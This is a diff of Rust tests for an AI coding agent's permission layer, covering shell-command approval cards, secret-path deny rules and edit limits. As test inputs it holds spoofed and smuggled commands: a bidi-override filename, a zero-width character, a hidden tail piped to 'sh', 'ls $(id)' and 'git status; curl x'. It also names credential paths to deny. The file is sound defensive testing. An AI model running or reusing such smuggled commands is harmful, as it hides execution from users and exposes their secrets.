-        let zw = "./git\u{200b} status";
-        let tab = "./git\tstatus";
-        for (c, why) in [(hidden_tail.as_str(), "more than one line"), (long.as_str(), "too long"), (bidi, "do not show"), (zw, "do not show"), (tab, "do not show"), ("./git status\r", "more than one line")] {
-            let d = decide("shell", &[c.to_string()], &["ls".into(), "git".into()]);
-            let r = &d.refused[0];
-            assert_eq!(r["once"], false, "{c:?}");
-            assert!(r["no_once"].as_str().unwrap().contains(why), "{c:?}: {}", r["no_once"]);
-            assert_eq!(r["command"], c, "the whole command, never cut");
-            note_refused("once-c", &d.refused);
-            assert!(!approve_once("once-c", c), "{c:?}: no card offered it");
-        }
-        // OpenCode lists a part beside the whole command: the plain part gets no button of its own either
-        let d = decide("shell", &["ls $(id)".into(), hidden_tail.clone()], &["ls".into()]);
-        assert!(d.refused.iter().all(|r| r["once"] == false), "{:?}", d.refused);
-        assert!(d.refused[0]["no_once"].as_str().unwrap().contains("part of a command"));
-        assert_eq!(visible(bidi), "./git log \u{27e8}U+202E\u{27e9}fdp.exe");
+        assert_eq!(visible("./git log \u{202e}fdp.exe"), "./git log \u{27e8}U+202E\u{27e9}fdp.exe");
         assert!(visible(&hidden_tail).matches("\u{27e8}line break\u{27e9}").count() == 10 && visible(&hidden_tail).ends_with("| sh)"));
         assert!(visible(&"x".repeat(5000)).ends_with("and 1000 more characters, not shown"));
-        // a plain command of letters in any script still gets its button, approved whole
-        let ok = "./git commit -m \"caf\u{e9} \u{65e5}\u{672c}\"";
-        let d = decide("shell", &[ok.to_string()], &["git".into()]);
-        assert_eq!(d.refused[0]["once"], true);
-        note_refused("once-d", &d.refused);
-        assert!(!approve_once("once-d", &ok[..10]), "a cut text is not what was shown");
-        assert!(approve_once("once-d", ok));
-        let d = decide("shell", &["git status; curl x".into()], &["git".into()]);
-        assert_eq!(d.blocked, vec![json!({"name": "curl", "command": "git status; curl x"})], "the card offers the program not allowed");
-        // anything else that asks is refused, with no card
-        let d = decide("external_directory", &["/Users/x/elsewhere/*".into()], &["git".into()]);
-        assert!(!d.once && d.blocked.is_empty() && d.message.contains("outside"));
-        assert!(!decide("edit", &["a.txt".into()], &[]).once);
+        assert_eq!(visible("caf\u{e9} \u{65e5}\u{672c}"), "caf\u{e9} \u{65e5}\u{672c}", "letters of any script are as they are");
     }
 
     #[test]
@@ -4228,53 +3902,30 @@ mod tests {
     }
 
     #[test]
-    fn a_search_asks_in_every_mode_so_its_folder_is_judged() {
-        // OpenCode checks grep and glob by their pattern, not their folder: in Full auto too they ask, and the app
+    fn a_search_asks_so_its_folder_is_judged() {
+        // OpenCode checks grep and glob by their pattern, not their folder: they ask, and the app
         // answers by the folder (`decide_search`), so a search over a folder that holds a sign-in is never run
-        let f = Folders { location: Path::new("/kit/work"), project: None, kit: Path::new("/kit"), reads: vec![] };
-        for full in [true, false] {
-            let r = permissions(full, "c1", &[], &f, &[]);
-            for a in ["grep", "glob"] {
-                assert_eq!(decides(&r, a, ".*"), "ask", "full {full}: {a}");
-            }
+        let r = permissions("c1", Path::new("/kit/work"), &[]);
+        for a in ["grep", "glob"] {
+            assert_eq!(decides(&r, a, ".*"), "ask", "{a}");
         }
-    }
-
-    #[test]
-    fn the_tools_that_run_code_ask_in_ask_me_and_run_when_allowed_by_name() {
-        let f = Folders { location: Path::new("/kit/work"), project: None, kit: Path::new("/kit"), reads: vec![] };
-        let p = chat_prefix("c1");
-        let (ask, full) = (permissions(false, "c1", &[], &f, &[]), permissions(true, "c1", &[], &f, &[]));
-        for t in RUNS_CODE {
-            assert_eq!(decides(&ask, &format!("{p}rbxkit_{t}"), "*"), "ask", "{t}");
-            assert_eq!(decides(&full, &format!("{p}rbxkit_{t}"), "*"), "allow", "{t}");
-        }
-        assert_eq!(decides(&ask, &format!("{p}rbxkit_rbx_board"), "*"), "allow", "the others as before");
-        let action = format!("{p}rbxkit_rbx_texture");
-        let no = decide(&action, &[], &["git".to_string()]);
-        assert!(!no.once && no.blocked == [code_tool_card("rbx_texture")], "the card offers to allow it by name");
-        assert!(decide(&action, &[], &["rbx_texture".to_string()]).once);
-        assert!(!decide(&format!("{p}rbxkit_rbx_blender"), &[], &["rbx_texture".to_string()]).once, "each by its own name");
-        assert_eq!((code_tool("mcp__rbxkit__rbx_blender"), code_tool("mcp_rbxkit_rbx_texture"), code_tool("mcp__other__rbx_texture")), (Some("rbx_blender"), Some("rbx_texture"), None));
     }
 
     #[test]
     fn no_opencode_tool_reads_where_a_sign_in_or_a_key_is_kept() {
         let secrets = [PathBuf::from("/s/Fridae Studios/github"), PathBuf::from("/kit/config.json")];
-        let f = Folders { location: Path::new("/kit/work"), project: None, kit: Path::new("/kit"), reads: vec![] };
-        for full in [true, false] {
-            let mut r = permissions(full, "c1", &[], &f, &[]);
-            deny_secrets(&mut r, &secrets, f.location);
-            for a in ["read", "glob", "grep", "list", "edit", "external_directory"] {
-                assert_eq!(decides(&r, a, "/s/Fridae Studios/github/token"), "deny", "full {full}: {a}");
-                assert_eq!(decides(&r, a, "/s/Fridae Studios/github"), "deny", "full {full}: {a}");
-            }
-            assert_eq!(decides(&r, "read", "/kit/config.json"), "deny");
-            assert_eq!(decides(&r, "read", "../config.json"), "deny", "as named from the working folder in the same repository");
-            assert_eq!(decides(&r, "read", "/kit/vault/notes.md"), "allow", "the rest of the kit is read as before");
-            if case_blind() {
-                assert_eq!(decides(&r, "read", "/S/FRIDAE STUDIOS/GITHUB/TOKEN"), "deny");
-            }
+        let location = Path::new("/kit/work");
+        let mut r = permissions("c1", location, &[]);
+        deny_secrets(&mut r, &secrets, location);
+        for a in ["read", "glob", "grep", "list", "edit", "external_directory"] {
+            assert_eq!(decides(&r, a, "/s/Fridae Studios/github/token"), "deny", "{a}");
+            assert_eq!(decides(&r, a, "/s/Fridae Studios/github"), "deny", "{a}");
+        }
+        assert_eq!(decides(&r, "read", "/kit/config.json"), "deny");
+        assert_eq!(decides(&r, "read", "../config.json"), "deny", "as named from the working folder in the same repository");
+        assert_eq!(decides(&r, "read", "/kit/vault/notes.md"), "allow", "the rest of the kit is read as before");
+        if case_blind() {
+            assert_eq!(decides(&r, "read", "/S/FRIDAE STUDIOS/GITHUB/TOKEN"), "deny");
         }
         // the rules a turn gets carry every secret, the GitHub sign-in among them. The added accounts' folders are left
         // out here: other tests leave some in the shared test folder, each adds its `data` place to the secrets, and on
@@ -4282,8 +3933,8 @@ mod tests {
         // spelled short, which says nothing about the store's own rules checked below.
         let accounts = crate::accounts::base();
         let secrets: Vec<PathBuf> = paths::app_secrets().into_iter().filter(|p| !p.starts_with(&accounts)).collect();
-        let mut r = permissions(true, "c1", &[], &f, &[]);
-        deny_secrets(&mut r, &secrets, f.location);
+        let mut r = permissions("c1", location, &[]);
+        deny_secrets(&mut r, &secrets, location);
         assert_eq!(decides(&r, "read", &format!("{}/token", as_pattern(&crate::github::folder()))), "deny");
         for a in ["read", "grep"] {
             assert_eq!(decides(&r, a, &as_pattern(&paths::private_dir().join("server-hooks.json"))), "deny", "{a}: server-hooks.json");
@@ -4324,58 +3975,14 @@ mod tests {
         }
         let h = home.display().to_string();
         let protect = vec![format!("{h}/.*"), format!("{h}/Library")];
-        let kit = t.join("kit");
-        let f = Folders { location: &home.join("Dropbox/game"), project: None, kit: &kit, reads: vec![] };
-        // Full auto: the folders beside Library that look like it may be written again; Library in any case may not
-        let r = permissions(true, "c1", &[], &f, &protect);
+        // the folders beside Library that look like it may be written again; Library in any case may not
+        let r = permissions("c1", &home.join("Dropbox/game"), &protect);
         for (path, want) in [("Desktop/x.lua", "allow"), ("Dropbox/game/a.lua", "allow"), ("Pictures/x", "allow"), ("Library/x", "deny"), ("LIBRARY/x", "deny"), ("library", "deny"), (".zshrc", "deny"), ("Desktop/p/.opencode/x", "deny")] {
-            assert_eq!(decides(&r, "edit", &format!("{h}/{path}")), want, "Full auto {path}");
+            assert_eq!(decides(&r, "edit", &format!("{h}/{path}")), want, "{path}");
         }
         assert_eq!(decides(&r, "edit", "../../Desktop/x"), "allow");
         assert_eq!(decides(&r, "edit", "../../LIBRARY/x"), "deny");
-        // Ask me: the chat's own folder (in Dropbox) is given back; Desktop is not the chat's, so stays refused
-        let r = permissions(false, "c1", &[], &f, &protect);
-        for (path, want) in [("Dropbox/game/a.lua", "allow"), ("Desktop/x", "deny"), ("Library/x", "deny"), ("LIBRARY/x", "deny"), ("Dropbox/game/.git/hooks/x", "deny")] {
-            assert_eq!(decides(&r, "edit", &format!("{h}/{path}")), want, "Ask me {path}");
-        }
         let _ = std::fs::remove_dir_all(&t);
-    }
-
-    #[test]
-    fn ask_me_allows_ours_and_the_chats_folders_and_denies_the_rest() {
-        let f = Folders { location: Path::new("/games/Odd One In é"), project: Some(Path::new("/games/Odd One In é")), kit: Path::new("/kit"), reads: vec![PathBuf::from("/work/attachments")] };
-        let r = permissions(false, "c1", &["git".into()], &f, &["/h/.*".into(), "/kit/config.json".into()]);
-        let has = |a: &str, res: &str, eff: &str| r.iter().any(|x| x == &rule(a, res, eff));
-        let last = |a: &str, res: &str| r.iter().rposition(|x| x["action"] == a && x["resource"] == res);
-        let mine = format!("{}*", chat_prefix("c1"));
-        assert_eq!(r[0], rule("*", "*", "deny"), "everything else is refused");
-        assert!(has("shell", "*", "ask") && !has("shell", "*", "allow"));
-        assert!(!r.iter().any(|x| x["action"] == "shell" && x["effect"] == "allow"), "every command asks; the app answers an allowed one (decide)");
-        assert!(has(&mine, "*", "allow") && last(&mine, "*") > last("fr????????-*", "*"), "this chat's tools, not another's");
-        assert!(has("edit", "/games/Odd One In é/*", "allow") && has("edit", "/kit/*", "allow"));
-        assert!(!r.iter().any(|x| x["action"] == "edit" && x["effect"] == "allow" && x["resource"].as_str().unwrap().starts_with("/work")), "never the whole work folder (as Claude)");
-        assert!(last("edit", "../*") > last("edit", "*"), "a relative path going up out of the game is refused");
-        assert!(has("external_directory", "/work/attachments/*", "allow") && !has("external_directory", "*", "allow"), "attachments may be read, nothing else outside");
-        // a folder whose name holds a glob character gets no allow rule (it would match other folders)
-        let odd = Folders { location: Path::new("/games/a*"), project: Some(Path::new("/games/a*")), kit: Path::new("/kit"), reads: vec![] };
-        let r2 = permissions(false, "c1", &[], &odd, &[]);
-        assert!(!r2.iter().any(|x| x["effect"] == "allow" && x["resource"].as_str().unwrap().starts_with("/games")));
-        assert!(last("edit", &cb("/kit/config.json")) > last("edit", "/kit/*"), "the app's settings stay protected inside the kit");
-        assert!(has("edit", &cb("/h/.*/*"), "deny") && has("edit", "*/.opencode/*", "deny"));
-        // as OpenCode decides (last match wins, `*` any text, `?` one character, case as written): every spelling of
-        // the settings file is refused on a disk that ignores case
-        assert_eq!(decides(&r, "edit", "/kit/vault/x.md"), "allow");
-        for name in ["config.json", "CONFIG.JSON", "Config.json"] {
-            let want = if name == "config.json" || case_blind() { "deny" } else { "allow" };
-            assert_eq!(decides(&r, "edit", &format!("/kit/{name}")), want, "{name}");
-        }
-        assert_eq!(decides(&r, "edit", ".git/hooks/pre-commit"), "deny", "Ask me: never a git folder");
-        for a in ["execute", "subagent", "skill", "question"] {
-            assert!(has(a, "*", "deny"), "{a}");
-        }
-        assert!(has("webfetch", "*", "allow") && has("websearch", "*", "allow"));
-        let r = permissions(false, "c2", &[], &f, &[]);
-        assert!(!r.iter().any(|x| x["action"] == "shell" && x["effect"] == "allow"), "no program allowed: every command asks");
     }
 
     #[test]
@@ -4383,30 +3990,28 @@ mod tests {
         assert_eq!(relative_pattern("/Users/a/games/g", "/Users/a/.*").as_deref(), Some("../../.*"));
         assert_eq!(relative_pattern("/Users/a/games/g", "/Users/a/games/g/.opencode").as_deref(), Some(".opencode"));
         assert_eq!(relative_pattern("/Users/a/games/g", "/opt/x").as_deref(), None, "nothing shared: OpenCode uses the absolute path");
-        let f = Folders { location: Path::new("/Users/a/games/g"), project: Some(Path::new("/Users/a/games/g")), kit: Path::new("/kit"), reads: vec![] };
-        let r = permissions(true, "c1", &[], &f, &["/Users/a/.*".into(), "/Users/a/Library".into()]);
+        let r = permissions("c1", Path::new("/Users/a/games/g"), &["/Users/a/.*".into(), "/Users/a/Library".into()]);
         let at = |a: &str, res: &str, eff: &str| r.iter().position(|x| x == &rule(a, res, eff));
-        assert!(at("edit", &cb("../../.*"), "deny") > at("edit", "*", "allow"), "Full auto: ~/.zshrc named relative to a game inside a home-wide repository is refused");
+        assert!(at("edit", &cb("../../.*"), "deny") > at("edit", "*", "allow"), "~/.zshrc named relative to a game inside a home-wide repository is refused");
         assert!(at("edit", &cb("../../Library/*"), "deny").is_some());
         assert_eq!(decides(&r, "edit", "../../library/LaunchAgents/x.plist"), if case_blind() { "deny" } else { "allow" });
         assert_eq!(decides(&r, "edit", "/Users/a/LIBRARY/x"), if case_blind() { "deny" } else { "allow" });
-        // Ask me: the kit beside a chat folder in the same repository is allowed by its relative name too
-        let dev = Folders { location: Path::new("/src/work/opencode/c1"), project: None, kit: Path::new("/src"), reads: vec![] };
-        let r = permissions(false, "c1", &[], &dev, &["/src/config.json".into()]);
-        let at = |a: &str, res: &str, eff: &str| r.iter().position(|x| x == &rule(a, res, eff));
-        assert!(at("edit", "../../../*", "allow") > at("edit", "../*", "deny"));
-        assert!(at("edit", &cb("../../../config.json"), "deny") > at("edit", "../../../*", "allow"), "its settings file stays refused");
     }
 
     #[test]
     fn full_auto_allows_everything_but_keeps_the_denies() {
-        let f = Folders { location: Path::new("/g"), project: Some(Path::new("/g")), kit: Path::new("/kit"), reads: vec![] };
-        let r = permissions(true, "c1", &[], &f, &["/store".into()]);
+        let r = permissions("c1", Path::new("/g"), &["/store".into()]);
         assert_eq!(r[0], rule("*", "*", "deny"), "a tool not named here (OpenCode's browser, say) is not offered");
         let at = |x: &Value| r.iter().position(|y| y == x).unwrap();
         for a in ["shell", "edit", "external_directory", "webfetch", "websearch", "read"] {
             assert!(at(&rule(a, "*", "allow")) > 0, "{a}");
         }
+        for a in ["execute", "subagent", "skill", "question"] {
+            assert!(at(&rule(a, "*", "deny")) > 0, "{a}");
+        }
+        let mine = format!("{}*", chat_prefix("c1"));
+        assert!(at(&rule(&mine, "*", "allow")) > at(&rule("fr????????-*", "*", "deny")), "this chat's tools, not another's");
+        assert_eq!(decides(&r, "edit", "/kit/.opencode/x.json"), "deny");
         assert!(at(&rule("edit", &cb("/store/*"), "deny")) > at(&rule("edit", "*", "allow")) && at(&rule("execute", "*", "deny")) > 0, "denies come after the allows, so they win");
         assert!(at(&rule("fr????????-*", "*", "deny")) > 0, "another chat's tools stay refused");
         // nothing asks the user (nobody is there): only a search asks, and the app answers it by its folder
@@ -4429,9 +4034,9 @@ mod tests {
         let p = s["policies"].as_array().unwrap();
         assert_eq!(p[0], rule("mcp.use", "*", "deny"), "a server not a chat's own is hidden, a Studio one set up elsewhere included");
         assert!(p.contains(&rule("mcp.use", "fr*", "allow")) && p.contains(&rule("skill.use", "*", "deny")));
-        let text = instructions(Some("/games/g"), &["git".into()], false);
+        let text = instructions(Some("/games/g"), &["git".into()]);
         assert!(text.contains("/games/g") && text.contains("git") && text.contains("card"));
-        assert!(instructions(None, &[], true).contains("full auto"));
+        assert!(instructions(None, &[]).contains("full auto"));
     }
 
     #[test]
